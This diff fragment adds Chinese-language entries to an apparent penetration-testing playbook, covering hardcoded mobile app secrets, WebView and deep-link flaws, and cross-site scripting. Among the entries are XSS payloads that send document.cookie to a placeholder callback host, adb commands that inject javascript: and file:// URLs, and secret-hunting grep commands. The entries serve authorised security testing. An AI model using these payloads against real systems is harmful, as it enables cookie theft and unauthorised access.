+    "title": "客户端硬编码密钥、签名算法与接口越权",
+    "lenses": ["client", "authz"],
+    "match": ["apk", "ipa", "android", "ios", "jsbundle", "hardcode", "sign", "aes", "hmac", "appkey", "encrypt"],
+    "stages": ["assess", "vuln-scan"],
+    "vuln_class": "client-secret",
+    "mutation_family": "auth-jwt",
+    "exploitability": 70,
+    "impact": "high",
+    "cost": "medium",
+    "noise": "low",
+    "statement": "移动端/前端把敏感密钥或签名逻辑放在客户端：可离线提取 AppSecret/AES 密钥/签名盐，伪造请求或解密流量进而越权",
+    "entry": "APK/IPA/JS bundle/小程序源码中的 {{FILE}}",
+    "precondition": "已有可读的客户端产物与授权分析环境",
+    "test_steps": [
+      "对 APK/IPA 做静态分析：strings、jadx、ghidra 或 hermes/JS 解包，搜索 secret、key、sign、aes、hmac、Authorization",
+      "定位签名参数算法与盐值，在本地复现签名并用抓包重放验证",
+      "用还原的密钥尝试解密流量/构造管理员请求，核对服务端是否只依赖客户端签名",
+      "记录密钥位置、算法与重放请求响应，不将密钥用于目标之外"
+    ],
+    "payloads": [
+      "grep -RInE 'secret|appkey|sign|hmac|aes|iv' {{DIR}}",
+      "jadx-gui {{APK}}；strings {{SO}} | grep -iE 'key|secret|sign'",
+      "Frida hook {{CLASS}}.{{METHOD}} 打印签名参数",
+      "重放重新签名的请求 {{ENDPOINT}}"
+    ],
+    "expected_evidence": "提取出可用于签名的密钥/算法并成功复现签名或以该签名调用成功",
+    "failure_signal": "关键密钥在服务端或由安全硬件保护、签名不可重放 → 转客户端存储/组件导出与 WebView 风险",
+    "alternative": "测 Android exported 组件、深链、WebView addJavascriptInterface、本地 SQLite/NSUserDefaults 中的 token 泄露",
+    "kill_criteria": "静态与动态均无法定位签名密钥且重放都被拒绝，置 refuted",
+    "references": [
+      {"title": "OWASP MASTG", "url": "https://mas.owasp.org/MASTG/"},
+      {"title": "OWASP Mobile Top 10", "url": "https://owasp.org/www-project-mobile-top-10/"}
+    ]
+  },
+  {
+    "id": "mobile.webview-scheme",
+    "domain": "mobile-client",
+    "title": "移动端 WebView、深链与 URL Scheme 风险",
+    "lenses": ["client", "client-exploit"],
+    "match": ["webview", "scheme", "deeplink", "intent", "url scheme", "javascript bridge", "android", "ios", "universal link"],
+    "stages": ["assess", "vuln-scan"],
+    "vuln_class": "client-webview",
+    "mutation_family": "xss",
+    "exploitability": 50,
+    "impact": "high",
+    "cost": "medium",
+    "noise": "low",
+    "statement": "App 的 WebView 加载外部可控 URL、导出 Activity/URL Scheme 未校验参数：可被诱导加载恶意页面、窃取 token 或执行 JS bridge 方法",
+    "entry": "AndroidManifest 中的 exported 组件、 {{SCHEME}}:// 深链、WebView.loadUrl 调用点",
+    "precondition": "已获得 APK 并能静态分析；动态验证需授权测试设备",
+    "test_steps": [
+      "静态分析 Manifest 的 exported 组件与 intent-filter，列出可被外部拉起的 Activity/Service/Receiver",
+      "定位 WebView 配置：setJavaScriptEnabled、addJavascriptInterface、setAllowFileAccess、shouldOverrideUrlLoading",
+      "在测试设备上通过 adb 传入 {{SCHEME}}:// 与 file://、intent:// 等 URL 验证是否加载或触发桥接方法",
+      "记录组件、URL、日志与影响（任意页面加载/本地文件读取/Token 外带）"
+    ],
+    "payloads": [
+      "adb shell am start -a android.intent.action.VIEW -d \"{{SCHEME}}://{{PATH}}?url=https://{{CALLBACK_HOST}}/x\"",
+      "adb shell am start -n {{PKG}}/{{EXPORTED_ACTIVITY}} --es url \"javascript:alert(document.domain)\"",
+      "adb shell am start -d \"file:///android_asset/{{FILE}}\""
+    ],
+    "expected_evidence": "外部请求成功唤起组件并加载可控 URL/执行 JS，或读取本地文件；logcat 与截图/回连为证",
+    "failure_signal": "WebView 禁 JS/仅加载白名单 HTTPS 且组件未导出 → 转本地存储 token 泄露或硬编码密钥",
+    "alternative": "检查 WebView 缓存、Cookie、LocalStorage 中的会话 token 与自定义 JS bridge 暴露的方法",
+    "kill_criteria": "无导出组件、深链全部校验签名/白名单且 WebView 配置安全，置 refuted",
+    "references": [
+      {"title": "Android WebView security", "url": "https://developer.android.com/privacy-and-security/risks/insecure-webview-configuration"},
+      {"title": "OWASP MASTG", "url": "https://mas.owasp.org/MASTG/"}
+    ]
+  },
+  {
+    "id": "web.xss-context",
+    "domain": "web-api",
+    "title": "跨站脚本（反射/存储/DOM 上下文）",
+    "lenses": ["injection", "client"],
+    "match": ["q=", "search", "keyword", "comment", "message", "html", "render", "markdown", "nickname", "xss"],
+    "stages": ["assess", "vuln-scan", "exploit"],
+    "vuln_class": "xss",
+    "mutation_family": "xss",
+    "exploitability": 70,
+    "impact": "medium",
+    "cost": "low",
+    "noise": "low",
+    "statement": "用户输入被拼接进 HTML/属性/JS 上下文且未按上下文编码：在 {{PARAM}} 放入带外载荷可在受害者浏览器执行脚本",
+    "entry": "{{ENDPOINT}} 的回显/存储字段 {{PARAM}}",
+    "precondition": "存在输入回显或可被他人浏览的存储输入，并能观察自控回连",
+    "test_steps": [
+      "先输入唯一无害标记串（如 xss{{RANDOM}}）定位它在响应源码中的上下文（标签间/属性内/script 字符串）",
+      "按上下文构造最小闭合载荷并用自控回连验证执行（document.domain/cookie 只取最小证明）",
+      "若为存储型：确认管理员或他人会浏览该页面，只在自己账号/授权测试窗口验证，不收集其他真实用户数据",
+      "记录触发页面、载荷、回连日志与上下文截图"
+    ],
+    "payloads": [
+      "{{PARAM}}=\"><svg/onload=fetch('//{{CALLBACK_HOST}}/x?c='+encodeURIComponent(document.cookie))>",
+      "{{PARAM}}=';fetch('//{{CALLBACK_HOST}}/x?c='+document.cookie)//",
+      "{{PARAM}}=<img src=x onerror=fetch('//{{CALLBACK_HOST}}/x')>",
+      "{{ENDPOINT}}#<img src=x onerror=fetch('//{{CALLBACK_HOST}}/x')>"
+    ],
+    "expected_evidence": "自控监听端收到来自目标浏览器的回连（含页面来源或脱敏 Cookie），或 DOM 中生成可执行节点",
+    "failure_signal": "尖括号/引号被实体编码且无 HTML 注入点 → 转 DOM 型：检查 location.hash、postMessage、innerHTML 汇点或上传 SVG/HTML 渲染链",
+    "alternative": "测存储型二次渲染（昵称、评论、工单、导出 HTML）与 CSP 允许的同源 JSONP；或改测 CSRF 与点击劫持",
+    "kill_criteria": "反射/存储/DOM 三类上下文与编码绕过均不再执行载荷，或输出被严格 JSON 编码，置 refuted",
+    "references": [
+      {"title": "PortSwigger XSS", "url": "https://portswigger.net/web-security/cross-site-scripting"},
+      {"title": "CWE-79 Cross-site Scripting", "url": "https://cwe.mitre.org/data/definitions/79.html"}
+    ]
+  }
+]
